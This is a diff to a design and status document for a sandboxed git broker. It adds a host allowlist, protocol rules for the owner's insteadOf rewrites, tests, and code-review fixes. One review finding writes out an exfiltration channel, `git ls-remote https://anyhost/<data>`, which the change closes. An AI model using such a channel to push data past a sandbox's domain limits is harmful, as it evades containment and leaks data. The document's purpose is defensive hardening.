@@ -3163,12 +3163,14 @@ is taken as given. Then:
   writes and every temp area). The owner's git then runs in `<state>/git-broker/<project>/remote.git`, the repo `brunna
   push` uses, named with `--git-dir` from its folder. Its environment is `git_remote.owner_env()`, from the broker's own
   environment: the owner's HOME, PATH, global config, ssh agent and proxies, and nothing from the request. It runs with
-  `git_remote.SAFE` (hooks off, fsck on, `ext` and `fd` off, no submodules), `protocol.allow=never`, and only the
-  remote's own protocol (`https`, `ssh` or `file`) allowed. The broker's own refspecs: the remote's heads and tags into
+  `git_remote.SAFE` (hooks off, fsck on, `ext` and `fd` off, no submodules), `protocol.allow=never`, and only two
+  protocols allowed: the URL's own, and the one the owner's own `url.<base>.insteadOf` rewrites it to (`ls-remote
+  --get-url` in the owned repo, no network). The broker's own refspecs: the remote's heads and tags into
   `refs/<platform>/fetched/heads/*` and `…/tags/*`, `--prune`. Nothing else is fetched: no `refs/replace/`, no
   `refs/pull/`, no notes.
-- **Any other https URL:** host, optional port and path, no credentials and no whitespace. It goes through the fetch
-  profile into a fresh staging bare repo, `<state>/git-broker/<project>/fetch/<id>.git`, made by the broker with
+- **Any other https URL:** host, optional port and path, no credentials and no whitespace, and the host in the
+  project's own network list (`policy` `network`: the platform's domains and the registry's `network`, which the owner
+  sets; a name or its subdomains), as its sessions may reach. It goes through the fetch profile into a fresh staging bare repo, `<state>/git-broker/<project>/fetch/<id>.git`, made by the broker with
   `init --bare --template=` and `OWNED_CONFIG`, and removed at the end of the call. Its environment is the broker's from
   scratch (`Broker.env`: no helper, no askpass, no prompt) with `credential.helper=` and only `https` allowed, so the
   fetch is anonymous.
@@ -3218,8 +3220,8 @@ writable folder. Outbound IP is open. Every Unix socket is denied but the name r
 - **Measured (12-03):** with every Unix socket denied, `git ls-remote https://<a real host>` fails with "Could not
   resolve host". With the resolver's socket allowed, it lists the refs, and TLS works with the Keychain services
   denied.
-- **What it widens:** nothing a sandboxed project's own processes lack: `service_profile` already leaves outbound open,
-  since Seatbelt can't filter by domain, so the project's `network` list isn't enforced here either.
+- **What it widens:** nothing the project's sessions may not reach: the broker takes a URL only when its host is in the
+  project's network list (above), checked before the profile runs, since Seatbelt can't filter by domain.
 
 **Measured** (`tests/test_git_network.py`; real Seatbelt). Every refused probe has a positive control that lands:
 - **Fetch by a remote's name:** the tracking refs, the tags and `FETCH_HEAD`; a second fetch says nothing and brings no
@@ -3245,7 +3247,7 @@ writable folder. Outbound IP is open. Every Unix socket is denied but the name r
     `remote.origin.url`, `status` clean, `fsck` clean), a fetch in the clone afterwards, `clone --no-checkout
     --no-tags`, and a clone into a folder that exists (refused, exit 128).
 - **Another https URL** (the same server, a path that needs no auth; the CA given to the broker, never through the
-  wrapper):
+  wrapper; `127.0.0.1` in the test project's network list):
   - fetch, `ls-remote`, clone (no `remote.origin.url`: the config op takes only the registry's) and pull;
   - the helper is never asked, and a path needing auth fails there. The control is the owner's side above, which the
     same server asks for credentials.
@@ -3267,6 +3269,15 @@ writable folder. Outbound IP is open. Every Unix socket is denied but the name r
   - control: with no profile, each write lands.
 - **No owner git in the project's repo:** every owner-side git, recorded at `run_owned` and `run_git`, names the owned
   repo or a staging repo with `--git-dir`, from a folder outside the project's, never with `-C`.
+- **The network list:** a host outside it (`example.invalid`, `127.0.0.2`, `localhost` for the listed `127.0.0.1`) is
+  refused before anything runs. Control: the listed host is fetched.
+- **The owner's `insteadOf`:** a registry https URL the owner's config rewrites to `file://` is fetched. Control: with
+  only the written URL's protocol allowed, git refuses the rewrite ("transport 'file' not allowed").
+- **A local upstream** (`branch.<name>.remote = .`, as the broker's own `branch --track` writes): `fetch` has nothing
+  to do, `pull --ff-only` takes the local branch, and no owner git runs.
+- **B2 on a fetch into `refs/heads/`:** a remote branch whose tree holds `x/HEAD` can't be fetched into a branch, as
+  a branch written by name can't (`commit_ok`); its tracking ref lands. Control: plain git fetches it into a branch.
+- **`clone -b <missing>`** is refused before any repo is made.
 - **Nothing is left:** no bundle in the private temp folder and no staging repo after any form.
 - **The session socket:** fetch, ls-remote, pull and clone each work over it, and push is refused there. The stand-in
   is the fenced service profile with the broker rule naming the session socket: no runtime's session rendering exists
@@ -3277,6 +3288,17 @@ writable folder. Outbound IP is open. Every Unix socket is denied but the name r
 **The race.** `tests/test_git_compose_race.py` `Network`: `pull --ff-only origin big` and `clone -q -b big
 <registry https URL>` under the swap of `d` with `ln -s .git d`, against the registry's remote served over https.
 The `full` tier runs 2 rounds of each.
+
+**The recorded run (12-03, git 2.54.0, Apple Git-157):** `GIT_BROKER_RACE_ROUNDS=40 GIT_BROKER_RACE_SECONDS=90`. It
+passed for both. In every round no file of the tree reached a git dir, no `rebase-merge/` or `index.lock` was left, and
+HEAD stayed where it was on every refused round.
+
+| operation | rounds | completed | refused | swaps |
+|---|---|---|---|---|
+| `pull` (network) | 62 | 9 | 53 | 46719 |
+| `clone` (network) | 83 | 0 | 83 | 2353 |
+
+As with slice b's clone from a path, the swap in a new clone's folder makes every round refuse.
 
 **Deviations from the slice text, each the safer or the only reading:**
 - **The credential is the owner's own**, as the slice text and the owner's decision 1 say: not the push grant's
@@ -3300,6 +3322,33 @@ The `full` tier runs 2 rounds of each.
   fetch profile's own errors are passed on, since nothing of the owner's is in them.
 - **`push` is refused on both sockets**, not only the service socket: platform push takes requests through the
   session request folder (`platform-push.md`), never through the broker.
+
+**After the blind code review (12-03).** Nothing blocking: no way was found for the project to steer the owner's git.
+The should-fix items, each fixed and tested (above):
+- **The owner's `url.<base>.insteadOf`** broke every owner-side fetch (only the written URL's protocol was allowed):
+  the rewritten URL's protocol is allowed too.
+- **The fetch profile widened a session's egress** to any host: a project with no services and a domain-limited
+  session gained a send channel (`git ls-remote https://anyhost/<data>`). Now the host must be in the project's own
+  network list.
+- **A local upstream** (`.`) was refused as a remote's name: `fetch` does nothing, `pull` merges or rebases onto the
+  local branch, `git pull . <branch>` too, and `fetch .` with refspecs says the way.
+- **A fetch into `refs/heads/`** skipped B2's tree check, which every by-name branch write runs: it runs it now.
+  Slice b's `fetch` from a path has the same gap, left as it is (its text says tags, notes and path fetches aren't
+  checked).
+- **A clone failing after its repo was made** said "nothing was run": `-b` of a missing branch is now checked before
+  the repo is made, and a later failure says where the repo was left and how to start again (git removes it; the
+  broker doesn't remove a recorded repo).
+
+Nits taken: the scheme `HTTPS://` in capitals; a remote's first URL (git's), not its last; a short name tried as a tag
+before a branch (git's order); `--prune` with a refspec refused with the way; a remote branch named `HEAD` never
+written over `refs/remotes/<name>/HEAD`; the staging repo's path out of the fetch profile's errors; the wait after a
+timeout's group stop bounded (a child outside the group, an ssh master, could hold the pipes). Left, said here: a clone
+from another URL writes `refs/remotes/origin/*` but no `remote.origin.url` (the config op takes only the registry's),
+so a fetch inside it names the URL; `--single-branch` is accepted and changes nothing; the remote's configured
+`fetch`, `prune` and `tagopt` aren't read (the broker's refspecs and the flags decide); `brunna push` and the broker
+share the owned repo without a common lock (separate namespaces; a collision on its config's first write or on
+`packed-refs` fails one call, which can be run again); the staging repo and the bundle have no size cap besides the
+call's deadline.
 
 **The live check (12-03).** `bin/policy.py`, `bin/sandboxed-run`, `bin/isolation.py`, `bin/registry.py` and
 `bin/runtime_claude.py` are byte-identical to main. `bin/seatbelt.py` only gains `git_fetch_profile` and
